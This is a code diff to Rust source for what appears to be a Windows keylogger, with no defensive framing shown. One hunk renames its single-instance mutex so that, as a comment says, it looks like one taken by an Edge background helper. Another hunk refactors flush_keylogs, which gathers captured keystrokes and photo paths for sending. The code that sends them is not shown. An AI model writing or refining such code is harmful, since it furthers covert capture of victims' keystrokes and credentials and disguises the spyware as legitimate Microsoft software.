@@ -27,7 +27,8 @@ use std::time::{Duration, Instant};
 use windows_sys::Win32::Foundation::{GetLastError, ERROR_ALREADY_EXISTS};
 use windows_sys::Win32::System::Threading::CreateMutexW;
 
-const MUTEX_NAME: &str = "Global\\OneDriveSync_EdgeCache_Mutex";
+/// Looks like the mutex an Edge background helper would take.
+const MUTEX_NAME: &str = "Global\\MicrosoftEdgeSyncMutex";
 
 /// Kept alive for the whole process lifetime so the mutex stays owned.
 static MUTEX_HANDLE: AtomicPtr<core::ffi::c_void> = AtomicPtr::new(std::ptr::null_mut());
@@ -182,30 +183,14 @@ fn flush_keylogs() {
         }
     }
 
-    // Read the keylog buffer via an atomic rename so no keystroke is lost.
-    let buffer_path = utils::keylog_buffer_path();
-    let temp_buffer_path = format!("{}\\keylog_buffer_temp.txt", utils::storage());
-    let mut content = String::new();
-    let buffer_size = std::fs::metadata(&buffer_path).map(|m| m.len()).unwrap_or(0);
-    if buffer_size > 0 {
-        if let Err(e) = std::fs::rename(&buffer_path, &temp_buffer_path) {
-            utils::log_message(&format!("Error renaming keylog buffer: {}", e));
-        }
-        if std::path::Path::new(&temp_buffer_path).exists() {
-            match std::fs::read_to_string(&temp_buffer_path) {
-                Ok(raw) => {
-                    if !raw.trim().is_empty() {
-                        content = keylog::process_keylog_text(&raw);
-                    }
-                    let _ = std::fs::remove_file(&temp_buffer_path);
-                }
-                Err(e) => utils::log_message(&format!(
-                    "Error processing temp keylog buffer: {}",
-                    e
-                )),
-            }
-        }
-    }
+    // Take everything captured so far: the RAM buffer is flushed first, then the buffer
+    // file is renamed to a temp file so no keystroke is lost.
+    let raw = keylog::take_keylog_text();
+    let content = if raw.trim().is_empty() {
+        String::new()
+    } else {
+        keylog::process_keylog_text(&raw)
+    };
 
     if photo_paths.is_empty() && content.trim().is_empty() {
         // Nothing to send: still bump the timestamps so we do not spin on every tick.
